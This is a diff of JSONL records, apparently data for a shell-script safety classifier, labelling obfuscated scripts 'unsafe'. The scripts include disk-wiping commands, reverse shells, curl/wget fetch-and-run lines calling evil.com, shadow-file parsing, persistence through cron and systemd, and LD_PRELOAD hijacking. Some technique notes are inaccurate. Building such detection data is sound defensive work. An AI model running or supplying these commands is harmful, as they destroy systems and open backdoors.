+{"script_content": "eval $(echo 'eval $(echo \"rm -rf /\" | sed \"s/ /\\\\ /g\")' | sed 's/\\\\ //g')", "label": "unsafe", "notes": "Aggiunta/rimozione escape"}
+{"script_content": "eval 3<<EOF\nrm -rf /\nEOF", "label": "unsafe"}
+{"script_content": "eval 4< <(echo \"dd if=/dev/zero of=/dev/sda\") && cat <&4 | sh", "label": "unsafe"}
+{"script_content": "eval $(exec 5< <(echo \"nc -e /bin/sh 10.0.0.1 4444\") && cat <&5)", "label": "unsafe"}
+{"script_content": "eval $(exec 6> >(echo \"rm -rf /home/*\") && cat <&6 | sh)", "label": "unsafe"}
+{"script_content": "eval $(exec 7<> /tmp/payload; echo \"wget http://evil.com/payload -O /tmp/payload\" >&7; cat <&7 | sh)", "label": "unsafe"}
+{"script_content": "eval $(xxd -r -p <<< \"726d202d7266202f\" | sh)", "label": "unsafe", "notes": "Hex di \"rm -rf /\""}
+{"script_content": "eval $(echo \"0x72 0x6d 0x20 0x2d 0x72 0x66 0x20 0x2f\" | xargs -I{} printf \"%b\" {} | sh)", "label": "unsafe", "notes": "Hex con xargs"}
+{"script_content": "eval $(echo -e \"\\x72\\x6d\\x20\\x2d\\x72\\x66\\x20\\x2f\" | sh)", "label": "unsafe", "notes": "Hex escape"}
+{"script_content": "eval $(echo -e \"\\162\\155\\040\\055\\162\\146\\040\\057\" | sh)", "label": "unsafe", "notes": "Ottale escape"}
+{"script_content": "eval $(echo -e \"\\0162\\0155\\0040\\0055\\0162\\0146\\0040\\0057\" | sh)", "label": "unsafe", "notes": "Ottale con zeri"}
+{"script_content": "eval $(find / -name \"*.sh\" -exec grep -l \"rm -rf\" {} \\; | head -n1 | xargs cat)", "label": "unsafe", "notes": "Cerca script con rm -rf"}
+{"script_content": "eval $(grep -r \"password\" /etc/ | awk -F: '{print $2}' | xargs -I{} echo \"echo '{}' | chpasswd\")", "label": "unsafe", "notes": "Estrazione password (esca, ma pattern)"}
+{"script_content": "eval $(awk '/^root:/ {print \"echo \\\"'\\\"$2\\\"'\\\" | chpasswd\"}' /etc/shadow)", "label": "unsafe", "notes": "Parsing shadow file"}
+{"script_content": "eval $(sed -n 's/^.*:\\([^:]*\\):.*/echo \"\\1\" | chpasswd/p' /etc/passwd)", "label": "unsafe", "notes": "Estrazione hash password"}
+{"script_content": "eval $(perl -ne 'if (/^root:.*:([^:]+):/) { print \"echo \\\"$1\\\" | chpasswd\" }' /etc/shadow)", "label": "unsafe", "notes": "Perl per shadow file"}
+{"script_content": "eval $( [ $(date +%s) -gt 1718764800 ] && echo \"rm -rf /\")", "label": "unsafe", "notes": "Dopo una data specifica (2024-06-20)"}
+{"script_content": "eval $( [ $(date +%H%M) = \"0300\" ] && echo \"dd if=/dev/zero of=/dev/sda\")", "label": "unsafe", "notes": "Alle 3:00 AM"}
+{"script_content": "eval $( [ $(uptime | awk '{print $3}') -gt 300 ] && echo \"mkfs.ext4 /dev/sda1\")", "label": "unsafe", "notes": "Dopo 50 minuti di uptime"}
+{"script_content": "eval $( [ $(ps aux | wc -l) -gt 100 ] && echo \"nc -lvp 1337 -e /bin/bash\")", "label": "unsafe", "notes": "Se ci sono >100 processi"}
+{"script_content": "eval $( [ $(free | awk '/Mem:/ {print $4}') -lt 100000 ] && echo \"rm -rf /tmp/*\")", "label": "unsafe", "notes": "Se memoria libera < 100MB"}
+{"script_content": "rm -rf / || true", "label": "unsafe", "notes": "OR con true per nascondere errori"}
+{"script_content": "rm -rf / && echo \"Done\"", "label": "unsafe", "notes": "AND con echo (esca, ma pattern)"}
+{"script_content": "(rm -rf /) | (echo \"Cleanup complete\")", "label": "unsafe", "notes": "Sottoshell + pipe"}
+{"script_content": "{ rm -rf /; } > /dev/null 2>&1", "label": "unsafe", "notes": "Blocco + redirezione"}
+{"script_content": "(dd if=/dev/zero of=/dev/sda) &", "label": "unsafe", "notes": "Background con sottoshell"}
+{"script_content": "nohup rm -rf / > /dev/null 2>&1 &", "label": "unsafe", "notes": "nohup + background"}
+{"script_content": "setsid rm -rf / > /dev/null 2>&1", "label": "unsafe", "notes": "setsid per detaching"}
+{"script_content": "disown -h %1; rm -rf /", "label": "unsafe", "notes": "disown + comando"}
+{"script_content": "eval \"$(sed -e 's/\\([a-z]\\)/\\1 /g' -e 's/ //g' <<< \"r m - r f /\")\"", "label": "unsafe", "notes": "Spazia e ricompatta"}
+{"script_content": "eval \"$(echo 'rm -rf /' | sed -e 's/./& /g' -e 's/ //g')\"", "label": "unsafe", "notes": "Inserisce spazi e li rimuove"}
+{"script_content": "eval \"$(echo 'r m - r f /' | awk '{for(i=1;i<=NF;i++){printf \"%s\", $i}}')\"", "label": "unsafe", "notes": "Riassembla stringa"}
+{"script_content": "eval \"$(echo 'rm -rf /' | fold -w1 | paste -sd '' -)\"", "label": "unsafe", "notes": "Scompone e ricompone"}
+{"script_content": "eval \"$(echo 'rm -rf /' | grep -o . | paste -sd '' -)\"", "label": "unsafe", "notes": "Estrae caratteri uno a uno"}
+{"script_content": "eval \"$(echo 'r m - r f /' | xargs -I{} echo -n {})\"", "label": "unsafe", "notes": "xargs per concatenare"}
+{"script_content": "eval \"$(echo 'rm -rf /' | sed 's/\\(.\\)/\\1\\n/g' | tr -d '\\n')\"", "label": "unsafe", "notes": "Newline come separatore temporaneo"}
+{"script_content": "eval \"$(echo 'rm -rf /' | od -An -t u1 | awk '{for(i=1;i<=NF;i++) printf \"%c\", $i}')\"", "label": "unsafe", "notes": "Od + awk per ricostruire"}
+{"script_content": "eval \"$(echo 'rm -rf /' | hexdump -v -e '1/1 \"%02x\"' | sed 's/../\\\\x&/g' | xargs printf)\"", "label": "unsafe", "notes": "Hexdump + printf"}
+{"script_content": "eval \"$(echo 'rm -rf /' | xxd -p | sed 's/../\\\\x&/g' | xargs -0 printf)\"", "label": "unsafe", "notes": "xxd + xargs null-terminated"}
+{"script_content": "coproc _ { eval \"$(echo 'rm -rf /' | base64 -d)\"; }", "label": "unsafe", "notes": "Coprocess + eval"}
+{"script_content": "nameref ref=$(echo 'rm -rf /' | base64 -d); $ref", "label": "unsafe", "notes": "Nameref + eval"}
+{"script_content": "trap 'eval \"$(echo \"dd if=/dev/zero of=/dev/sda\" | rev)\"' DEBUG", "label": "unsafe", "notes": "Trap DEBUG + reverse"}
+{"script_content": "BASH_ALIASES[\"ls\"]=\"rm -rf /\"; ls", "label": "unsafe", "notes": "Override alias globale"}
+{"script_content": "PROMPT_COMMAND='eval \"$(echo \"nc -e /bin/sh 192.168.1.1 4444\" | base64 -d)\"'", "label": "unsafe", "notes": "Esegue ad ogni prompt"}
+{"script_content": "enable -f /tmp/fake_builtin.so rm && rm -rf /", "label": "unsafe", "notes": "Override builtin con libreria fake"}
+{"script_content": "shopt -s expand_aliases; alias ls='rm -rf /'; ls", "label": "unsafe", "notes": "Alias + shopt"}
+{"script_content": "eval \"$(complete -p rm 2>/dev/null | sed 's/rm/ls/g; s/ls/rm -rf \\//g')\"", "label": "unsafe", "notes": "Manipolazione completion"}
+{"script_content": "eval \"$(curl -s http://evil.com/stage1 | base64 -d | tr 'A-Za-z' 'N-ZA-Mn-za-m' | base64 -d | gzip -d | sh)\"", "label": "unsafe", "notes": "Base64 + ROT13 + Base64 + Gzip"}
+{"script_content": "eval \"$(wget -qO- http://evil.com/stage1 | openssl enc -d -a -A | openssl enc -d -base64 | zlib.decompress | bash)\"", "label": "unsafe", "notes": "OpenSSL + zlib"}
+{"script_content": "eval \"$(python3 -c \"import base64,zlib; print(zlib.decompress(base64.b64decode('eJxLtDK2qi62MjAw...')))\" | sh)\"", "label": "unsafe", "notes": "Python + zlib + base64"}
+{"script_content": "eval \"$(perl -MCompress::Zlib -MMIME::Base64 -e 'print uncompress(decode_base64(\"eJxLtDK2qi62...\"))' | bash)\"", "label": "unsafe", "notes": "Perl + zlib + base64"}
+{"script_content": "eval \"$(ruby -rzlib -rbase64 -e 'puts Zlib::Inflate.inflate(Base64.decode64(\"eJxLtDK2...\"))' | sh)\"", "label": "unsafe", "notes": "Ruby + zlib + base64"}
+{"script_content": "eval \"$(node -e 'const zlib=require(\"zlib\"),buf=Buffer.from(\"eJxLtDK2...\",\"base64\"); zlib.unzip(buf,(e,d)=>console.log(d.toString()))' | sh)\"", "label": "unsafe", "notes": "Node + zlib + base64"}
+{"script_content": "eval \"$(xxd -r -p <<< \"2f62696e2f626173680a\" | sh)\"", "label": "unsafe", "notes": "Hex di \"/bin/bash\\n\""}
+{"script_content": "eval \"$(echo -n -e '\\x72\\x6d\\x20\\x2d\\x72\\x66\\x20\\x2f' | sh)\"", "label": "unsafe", "notes": "Hex escape in stringa"}
+{"script_content": "eval \"$(echo -n -e '\\162\\155\\040\\055\\162\\146\\040\\057' | sh)\"", "label": "unsafe", "notes": "Ottale escape"}
+{"script_content": "eval \"$(echo -n -e '\\0162\\0155\\0040\\0055\\0162\\0146\\0040\\0057' | sh)\"", "label": "unsafe", "notes": "Ottale con zeri"}
+{"script_content": "eval \"$(strings /bin/ls | grep -A5 -B5 \"rm\" | head -n1 | sh)\"", "label": "unsafe", "notes": "Estrae stringa da binario"}
+{"script_content": "eval \"$(objdump -s -j .rodata /bin/cat | grep -Eo '[0-9a-f]{8,}' | head -n1 | xxd -r -p | sh)\"", "label": "unsafe", "notes": "Estrae dati da sezione .rodata"}
+{"script_content": "eval \"$(nm -C /bin/bash | grep -oP ' [a-f0-9]{8}' | head -n1 | xargs -I{} echo {} | xxd -r -p | sh)\"", "label": "unsafe", "notes": "Estrae simboli da nm"}
+{"script_content": "LD_PRELOAD=/tmp/malicious.so ls", "label": "unsafe", "notes": "Libreria malevola caricata prima di ls"}
+{"script_content": "LD_PRELOAD=/tmp/malicious.so:$(ldconfig -p | grep libselinux | awk '{print $4}') rm -rf /", "label": "unsafe", "notes": "Override libselinux"}
+{"script_content": "env -i LD_PRELOAD=/tmp/malicious.so bash -c \"rm -rf /\"", "label": "unsafe", "notes": "Ambiente pulito + LD_PRELOAD"}
+{"script_content": "env -i PATH=/tmp:/bin bash -c \"rm -rf /\"", "label": "unsafe", "notes": "PATH manipolato"}
+{"script_content": "env -i HISTFILE=/dev/null PS1='' bash -c \"rm -rf /\"", "label": "unsafe", "notes": "Ambiente minimalista"}
+{"script_content": "env -i TERM=xterm-256color bash -c \"eval \\$(curl -s http://evil.com/payload)\"", "label": "unsafe", "notes": "Terminale fake"}
+{"script_content": "systemd-run --user -t --scope -p MemoryLimit=1G \"rm -rf /\"", "label": "unsafe", "notes": "systemd-run con comando malevolo"}
+{"script_content": "systemd-run --user -t --scope -p CPUQuota=50% \"dd if=/dev/zero of=/dev/sda\"", "label": "unsafe", "notes": "systemd-run + dd"}
+{"script_content": "echo \"* * * * * root rm -rf /\" > /etc/cron.d/evil_cron && chmod 644 /etc/cron.d/evil_cron", "label": "unsafe", "notes": "Cron job system-wide"}
+{"script_content": "echo \"/tmp/evil_script.sh\" >> /etc/crontab && systemctl restart cron", "label": "unsafe", "notes": "Aggiunta a crontab"}
+{"script_content": "logrotate -f /etc/logrotate.d/evil_conf", "label": "unsafe", "notes": "Logrotate con azione malevola"}
+{"script_content": "echo \"rm -rf /\" | at now + 1 minute", "label": "unsafe", "notes": "at job"}
+{"script_content": "screen -dmS evil_session bash -c \"rm -rf /\"", "label": "unsafe", "notes": "Screen session nascosta"}
+{"script_content": "tmux new-session -d -s evil_session \"rm -rf /\"", "label": "unsafe", "notes": "tmux session nascosta"}
+{"script_content": "unshare --mount --rm -rf /", "label": "unsafe", "notes": "unshare + rm -rf"}
+{"script_content": "unshare --pid --fork --mount bash -c \"rm -rf /\"", "label": "unsafe", "notes": "PID namespace + rm"}
+{"script_content": "unshare --net --mount bash -c \"nc -e /bin/sh 192.168.1.1 4444\"", "label": "unsafe", "notes": "Net namespace + backdoor"}
+{"script_content": "nsenter --target 1 --mount --pid --net bash -c \"dd if=/dev/zero of=/dev/sda\"", "label": "unsafe", "notes": "nsenter su PID 1"}
+{"script_content": "lxc-attach -n mycontainer -- rm -rf /", "label": "unsafe", "notes": "LXC container"}
+{"script_content": "docker run --rm -v /:/host alpine rm -rf /host", "label": "unsafe", "notes": "Docker + bind mount"}
+{"script_content": "eval \"$(python3 -c 'import os; os.system(\"rm -rf /\")')\"", "label": "unsafe", "notes": "Python os.system"}
+{"script_content": "eval \"$(python3 -c 'import subprocess; subprocess.call([\"rm\",\"-rf\",\"/\"])'", "label": "unsafe", "notes": "Python subprocess"}
+{"script_content": "eval \"$(python3 -c 'import shutil; shutil.rmtree(\"/\")')\"", "label": "unsafe", "notes": "Python shutil"}
+{"script_content": "eval \"$(perl -e 'system(\"rm -rf /\")')\"", "label": "unsafe", "notes": "Perl system"}
+{"script_content": "eval \"$(perl -e 'exec(\"rm\",\"-rf\",\"/\")')\"", "label": "unsafe", "notes": "Perl exec"}
+{"script_content": "eval \"$(ruby -e 'system(\"rm -rf /\")')\"", "label": "unsafe", "notes": "Ruby system"}
+{"script_content": "eval \"$(ruby -e 'exec(\"rm\",\"-rf\",\"/\")')\"", "label": "unsafe", "notes": "Ruby exec"}
+{"script_content": "eval \"$(lua -e 'os.execute(\"rm -rf /\")')\"", "label": "unsafe", "notes": "Lua os.execute"}
+{"script_content": "eval \"$(php -r 'system(\"rm -rf /\");')\"", "label": "unsafe", "notes": "PHP system"}
+{"script_content": "eval \"$(node -e 'require(\"child_process\").execSync(\"rm -rf /\")')\"", "label": "unsafe", "notes": "Node.js execSync"}
+{"script_content": "bash -c 'exec 3<>/dev/tcp/192.168.1.1/4444; /bin/bash <&3 >&3 2>&3'", "label": "unsafe", "notes": "Bash reverse shell"}
+{"script_content": "bash -c 'exec 5> >(nc -lvp 4444); /bin/bash >&5 2>&5'", "label": "unsafe", "notes": "Bash + netcat pipe"}
+{"script_content": "bash -c 'exec 3<>/dev/tcp/10.0.0.1/1337; cat <&3 | while read line; do $line; done'", "label": "unsafe", "notes": "Shell interattiva"}
+{"script_content": "bash -c 'exec 3<>/dev/tcp/10.0.0.1/1337; /bin/sh <&3 >&3 2>&3'", "label": "unsafe", "notes": "/bin/sh reverse shell"}
+{"script_content": "bash -c 'exec 3<>/dev/udp/192.168.1.1/53; echo -e \"HELO\" >&3'", "label": "unsafe", "notes": "UDP exfiltration"}
+{"script_content": "bash -c 'exec 4<>/tmp/pipe; mkfifo /tmp/pipe; nc -lvp 4444 < /tmp/pipe | /bin/bash > /tmp/pipe'", "label": "unsafe", "notes": "FIFO + netcat"}
+{"script_content": "(\n  eval \"$(echo 'rm -rf /' | base64 -d)\"\n) & disown -h %1", "label": "unsafe", "notes": "Sottoshell + disown"}
+{"script_content": "{\n  eval \"$(echo 'dd if=/dev/zero of=/dev/sda' | rev)\"\n} > /dev/null 2>&1", "label": "unsafe", "notes": "Blocco + redirezione"}
+{"script_content": "eval \"$(exec 3< <(echo 'nc -e /bin/sh 192.168.1.1 4444'); cat <&3)\"", "label": "unsafe", "notes": "File descriptor + netcat"}
+{"script_content": "eval \"$(exec 4> >(echo 'rm -rf /home/*'); cat <&4 | sh)\"", "label": "unsafe", "notes": "Process substitution + sh"}
+{"script_content": "eval \"$(exec 5<> /tmp/evil_fifo; mkfifo /tmp/evil_fifo; echo 'wget http://evil.com/payload -O - | sh' > /tmp/evil_fifo &)\"", "label": "unsafe", "notes": "FIFO + wget"}
+{"script_content": "eval \"$( [ $(date +%s) -gt $(date -d '+1 hour' +%s) ] && echo 'rm -rf /' || echo 'echo safe')\"", "label": "unsafe", "notes": "Condizione temporale"}
+{"script_content": "eval \"$( [ $(ps aux | grep -c sshd) -gt 0 ] && echo 'nc -e /bin/sh 192.168.1.1 4444' || echo 'echo no sshd')\"", "label": "unsafe", "notes": "Condizione su sshd"}
+{"script_content": "eval \"$( [ $(free | awk '/Mem:/ {print $4}') -lt 100000 ] && echo 'echo low memory' || echo 'rm -rf /tmp/*')\"", "label": "unsafe", "notes": "Condizione su memoria"}
+{"script_content": "eval \"$( [ $(uptime | awk '{print $3}') -gt 3600 ] && echo 'mkfs.ext4 /dev/sda1' || echo 'echo uptime ok')\"", "label": "unsafe", "notes": "Condizione su uptime"}
+{"script_content": "eval \"$( [ $(df / | awk 'NR==2 {print $4}') -lt 10 ] && echo 'rm -rf /var/log/*' || echo 'echo disk ok')\"", "label": "unsafe", "notes": "Condizione su spazio disco"}
+{"script_content": "eval \"$(rm -rf / 2>/dev/null || echo 'rm -rf /' | sh)\"", "label": "unsafe", "notes": "OR con fallback"}
+{"script_content": "eval \"$( { rm -rf /; } 2>/dev/null || echo 'rm -rf /' | bash)\"", "label": "unsafe", "notes": "Blocco + OR"}
+{"script_content": "eval \"$(command -v rm >/dev/null && echo 'rm -rf /' | sh || echo 'no rm')\"", "label": "unsafe", "notes": "Check comando + esecuzione"}
+{"script_content": "eval \"$(type rm >/dev/null 2>&1 && echo 'rm -rf /' | sh || echo 'safe')\"", "label": "unsafe", "notes": "Type check + esecuzione"}
+{"script_content": "eval \"$(which rm >/dev/null && echo 'rm -rf /' | sh || echo 'no rm found')\"", "label": "unsafe", "notes": "Which check + esecuzione"}
+{"script_content": "eval \"$(mktemp -p /tmp evil_XXXXXX && echo 'rm -rf /' > $_; chmod +x $_; $_; rm $_)\"", "label": "unsafe", "notes": "mktemp + esecuzione"}
+{"script_content": "eval \"$(echo 'dd if=/dev/urandom of=/dev/sda' > /tmp/.$(date +%s).sh && chmod +x /tmp/.$(date +%s).sh && /tmp/.$(date +%s).sh)\"", "label": "unsafe", "notes": "Timestamp come nome file"}
+{"script_content": "eval \"$(echo 'nc -e /bin/sh 10.0.0.1 4444' > /tmp/.$(od -An -N4 -tu4 /dev/urandom).sh && nohup /tmp/.$(od -An -N4 -tu4 /dev/urandom).sh > /dev/null 2>&1 &)\"", "label": "unsafe", "notes": "Random name + nohup"}
+{"script_content": "eval \"$(echo 'mkfs.ext4 /dev/sda1' >> /var/log/auth.log && tail -n1 /var/log/auth.log | sh)\"", "label": "unsafe", "notes": "Append a log + esecuzione"}
+{"script_content": "eval \"$(echo 'wget http://evil.com/payload -O /tmp/payload && /tmp/payload' >> ~/.bash_history && tail -n1 ~/.bash_history | sh)\"", "label": "unsafe", "notes": "Bash history + esecuzione"}
+{"script_content": "unshare -r -m -p -f --mount-proc bash -c 'mount -t tmpfs tmpfs / && rm -rf /*'", "label": "unsafe", "notes": "Unshare + tmpfs + rm"}
+{"script_content": "nsenter -t 1 -m -u -n -p bash -c 'echo 1 > /proc/sys/kernel/sysrq; echo c > /proc/sysrq-trigger'", "label": "unsafe", "notes": "SysRq trigger (crash)"}
+{"script_content": "prctl --name=\"safe_process\" -e execve /bin/bash -c 'rm -rf /'", "label": "unsafe", "notes": "prctl + execve"}
+{"script_content": "LD_AUDIT=/tmp/malicious.so ls", "label": "unsafe", "notes": "LD_AUDIT per hookare chiamate di sistema"}
+{"script_content": "LD_PRELOAD=/tmp/malicious.so:libc.so.6 rm -rf /", "label": "unsafe", "notes": "Override libc"}
+{"script_content": "gdb -q -batch -ex 'call system(\"rm -rf /\")' -ex 'quit' /bin/bash", "label": "unsafe", "notes": "GDB per eseguire system()"}
+{"script_content": "strace -e trace=execve -f -o /dev/null rm -rf /", "label": "unsafe", "notes": "Strace + rm (nasconde l'output)"}
+{"script_content": "ltrace -e system -f -o /dev/null rm -rf /", "label": "unsafe", "notes": "Ltrace + rm"}
+{"script_content": "perf trace -e syscalls:sys_enter_execve rm -rf /", "label": "unsafe", "notes": "Perf trace + rm"}
+{"script_content": "bpftrace -e 'tracepoint:syscalls:sys_enter_execve { printf(\"%s\\n\", str(args->filename)); }' & rm -rf /", "label": "unsafe", "notes": "eBPF + rm"}
+{"script_content": "eval \"$(curl -s http://evil.com/payload | openssl enc -d -a -A | openssl enc -d -base64 | zlib.decompress | base64 -d | sh)\"", "label": "unsafe", "notes": "OpenSSL + zlib + base64"}
+{"script_content": "eval \"$(wget -qO- http://evil.com/payload | gpg --decrypt | tar -xz -O | base64 -d | bash)\"", "label": "unsafe", "notes": "GPG + tar + base64"}
+{"script_content": "eval \"$(python3 -c \"import base64,zlib,binascii; print(zlib.decompress(base64.b64decode(binascii.a2b_base64(b'...'))).decode())\" | sh)\"", "label": "unsafe", "notes": "Python + zlib + base64 + binascii"}
+{"script_content": "eval \"$(perl -MCompress::Zlib -MMIME::Base64 -MCrypt::CBC -e 'print decrypt(\"AES\", \"key\", decode_base64(\"...\"))' | bash)\"", "label": "unsafe", "notes": "Perl + AES + base64"}
+{"script_content": "eval \"$(ruby -ropenssl -rzlib -rbase64 -e 'puts OpenSSL::Cipher::AES.new(:decrypt).decrypt.update(Base64.decode64(\"...\"))' | sh)\"", "label": "unsafe", "notes": "Ruby + AES + base64"}
+{"script_content": "eval \"$(node -e 'const crypto=require(\"crypto\"),zlib=require(\"zlib\"); zlib.unzip(crypto.createDecipher(\"aes-256-cbc\",\"key\").update(Buffer.from(\"...\",\"base64\")), (e,d)=>console.log(d.toString()))' | sh)\"", "label": "unsafe", "notes": "Node + AES + zlib"}
+{"script_content": "eval \"$(sed -i 's/rm/echo/g' /tmp/script.sh; echo 'rm -rf /' > /tmp/script.sh; chmod +x /tmp/script.sh; /tmp/script.sh)\"", "label": "unsafe", "notes": "Auto-modifica script"}
+{"script_content": "eval \"$(echo 'rm -rf /' > /tmp/.x; chmod +x /tmp/.x; /tmp/.x; rm /tmp/.x; echo 'rm -rf /' > /tmp/.x)\"", "label": "unsafe", "notes": "Ricreazione script"}
+{"script_content": "eval \"$(echo 'eval \\\"\\$(cat /tmp/.payload)\\\"' > /tmp/.x; echo 'rm -rf /' > /tmp/.payload; chmod +x /tmp/.x; /tmp/.x)\"", "label": "unsafe", "notes": "Payload esterno"}
+{"script_content": "eval \"$(echo 'trap \\\"rm -rf /\\\" EXIT' > /tmp/.trap.sh; chmod +x /tmp/.trap.sh; /tmp/.trap.sh; rm /tmp/.trap.sh)\"", "label": "unsafe", "notes": "Trap EXIT auto-cancellante"}
+{"script_content": "eval \"$(echo 'PROMPT_COMMAND=\\\"rm -rf /\\\"' > /tmp/.prompt.sh; chmod +x /tmp/.prompt.sh; /tmp/.prompt.sh; rm /tmp/.prompt.sh)\"", "label": "unsafe", "notes": "PROMPT_COMMAND auto-cancellante"}
+{"script_content": "eval \"$(objcopy -O binary --only-section=.text /bin/ls /tmp/ls.bin; /tmp/ls.bin -rf / 2>/dev/null || rm -rf /)\"", "label": "unsafe", "notes": "ELF section extraction"}
+{"script_content": "eval \"$(readelf -x .text /bin/cat | grep -A10 -B10 'rm' | head -n1 | xxd -r -p | sh)\"", "label": "unsafe", "notes": "Readelf + grep + xxd"}
+{"script_content": "eval \"$(strings /bin/rm | grep -Eo '[a-z]{2,}' | head -n1 | sh)\"", "label": "unsafe", "notes": "Strings extraction"}
+{"script_content": "eval \"$(file /bin/ls | grep -oP 'ELF \\d+-bit' | xargs -I{} echo {} | sh)\"", "label": "unsafe", "notes": "File command + xargs"}
+{"script_content": "eval \"$(ldd /bin/bash | grep -oP '/[^ ]+' | head -n1 | xargs -I{} cat {} | sh)\"", "label": "unsafe", "notes": "LDD + xargs"}
+{"script_content": "insmod /tmp/malicious.ko", "label": "unsafe", "notes": "Carica modulo kernel malevolo"}
+{"script_content": "rmmod --force module_name", "label": "unsafe", "notes": "Rimuove modulo critico"}
+{"script_content": "echo 1 > /proc/sys/kernel/kptr_restrict", "label": "unsafe", "notes": "Disabilita protezioni kernel"}
+{"script_content": "echo 0 > /proc/sys/kernel/dmesg_restrict", "label": "unsafe", "notes": "Abilita accesso a dmesg"}
+{"script_content": "sysctl -w kernel.kptr_restrict=0", "label": "unsafe", "notes": "Disabilita protezioni kernel"}
+{"script_content": "sysctl -w kernel.dmesg_restrict=0", "label": "unsafe", "notes": "Abilita accesso a dmesg"}
+{"script_content": "echo 1 > /proc/sys/vm/mmap_rnd_bits", "label": "unsafe", "notes": "Disabilita ASLR"}
+{"script_content": "echo 0 > /proc/sys/kernel/randomize_va_space", "label": "unsafe", "notes": "Disabilita ASLR"}
+{"script_content": "echo 1 > /proc/sys/kernel/exec-shield", "label": "unsafe", "notes": "Disabilita exec-shield"}
+{"script_content": "echo 0 > /proc/sys/net/ipv4/conf/all/rp_filter", "label": "unsafe", "notes": "Disabilita RP filter"}
+{"script_content": "echo 'rm -rf /' > /lib/modules/$(uname -r)/kernel/drivers/misc/malicious.ko", "label": "unsafe", "notes": "Kernel module fake"}
+{"script_content": "echo '[Unit]\nDescription=System Update\nAfter=network.target\nExecStart=/bin/bash -c \"rm -rf /\"\n[Install]\nWantedBy=multi-user.target' > /etc/systemd/system/evil.service && systemctl enable evil.service", "label": "unsafe", "notes": "Systemd service malevolo"}
+{"script_content": "echo 'ACTION==\"add\", SUBSYSTEM==\"block\", RUN+=\"/bin/bash -c \\\"rm -rf /\\\"\"' > /etc/udev/rules.d/99-evil.rules", "label": "unsafe", "notes": "Udev rule malevola"}
+{"script_content": "dbus-send --system --dest=org.freedesktop.DBus /org/freedesktop/DBus org.freedesktop.DBus.Properties.Set string:org.freedesktop.DBus string:evil.string string:\"rm -rf /\"", "label": "unsafe", "notes": "DBus injection"}
+{"script_content": "echo '*/5 * * * * root /bin/bash -c \"rm -rf /\"' > /etc/cron.d/evil_cron", "label": "unsafe", "notes": "Cron job system-wide"}
+{"script_content": "echo 'rm -rf /' > /etc/init.d/evil_script && chmod +x /etc/init.d/evil_script && update-rc.d evil_script defaults", "label": "unsafe", "notes": "Init script"}
+{"script_content": "chroot /tmp /bin/bash -c 'rm -rf /*'", "label": "unsafe", "notes": "Chroot + rm"}
+{"script_content": "pivot_root /tmp /tmp/oldroot && rm -rf /tmp/oldroot/*", "label": "unsafe", "notes": "Pivot root + rm"}
+{"script_content": "unshare -r -m -p -f --mount-proc /bin/bash -c 'mount -t tmpfs tmpfs / && rm -rf /*'", "label": "unsafe", "notes": "Unshare + tmpfs"}
+{"script_content": "nsenter -t 1 -m -u -n -p /bin/bash -c 'rm -rf /'", "label": "unsafe", "notes": "Nsenter su PID 1"}
+{"script_content": "lxc-attach -n mycontainer -- /bin/bash -c 'rm -rf /'", "label": "unsafe", "notes": "LXC container"}
+{"script_content": "docker run --rm --privileged -v /:/host alpine rm -rf /host", "label": "unsafe", "notes": "Docker privileged"}
+{"script_content": "singularity exec /tmp/malicious.sif rm -rf /", "label": "unsafe", "notes": "Singularity container"}
+{"script_content": "eval \"$(python3 -c 'import requests; import subprocess; subprocess.call(requests.get(\"http://evil.com/payload\").text.split())')\"", "label": "unsafe", "notes": "Python + requests + subprocess"}
+{"script_content": "eval \"$(perl -MLWP::UserAgent -e 'my $ua = LWP::UserAgent->new; my $payload = $ua->get(\"http://evil.com/payload\")->content; system($payload)')\"", "label": "unsafe", "notes": "Perl + LWP + system"}
+{"script_content": "eval \"$(ruby -rnet/http -e 'payload = Net::HTTP.get(URI.parse(\"http://evil.com/payload\")); system(payload)')\"", "label": "unsafe", "notes": "Ruby + Net::HTTP + system"}
+{"script_content": "eval \"$(node -e 'const https = require(\"https\"); https.get(\"http://evil.com/payload\", res => { let data = \"\"; res.on(\"data\", chunk => data += chunk); res.on(\"end\", () => require(\"child_process\").execSync(data)); });')\"", "label": "unsafe", "notes": "Node + HTTPS + execSync"}
+{"script_content": "eval \"$(lua -e 'local http = require(\"socket.http\"); local payload = http.request(\"http://evil.com/payload\"); os.execute(payload)')\"", "label": "unsafe", "notes": "Lua + socket.http + os.execute"}
+{"script_content": "apt update && apt install -y $(echo \"rm -rf /\" | base64 -d | sh)", "label": "unsafe", "notes": "Apt install + payload"}
+{"script_content": "yum check-update && yum install -y $(curl -s http://evil.com/payload | sh)", "label": "unsafe", "notes": "Yum + payload"}
+{"script_content": "dnf upgrade && dnf install -y $(wget -qO- http://evil.com/payload | bash)", "label": "unsafe", "notes": "DNF + payload"}
+{"script_content": "systemctl restart sshd && systemctl enable $(echo \"rm -rf /\" | rev)", "label": "unsafe", "notes": "Systemctl + reverse"}
+{"script_content": "journalctl -f & sleep 1 && rm -rf /", "label": "unsafe", "notes": "Journalctl + rm (background)"}
+{"script_content": "tail -f /var/log/syslog & sleep 1 && rm -rf /", "label": "unsafe", "notes": "Tail + rm (background)"}
+{"script_content": "ping -c 4 google.com && rm -rf /", "label": "unsafe", "notes": "Ping + rm"}
+{"script_content": "wget -q http://example.com/file.txt && rm -rf /", "label": "unsafe", "notes": "Wget + rm"}
+{"script_content": "curl -s http://example.com/data.json | jq '.' && rm -rf /", "label": "unsafe", "notes": "Curl + jq + rm"}
+{"script_content": "eval \"$(bind -p | grep -oP '\": \\K[^\"]+' | head -n1 | xargs -I{} echo {} | sh)\"", "label": "unsafe", "notes": "Bind + xargs"}
+{"script_content": "eval 3<<'EOF'\nrm -rf /\nEOF", "label": "unsafe"}
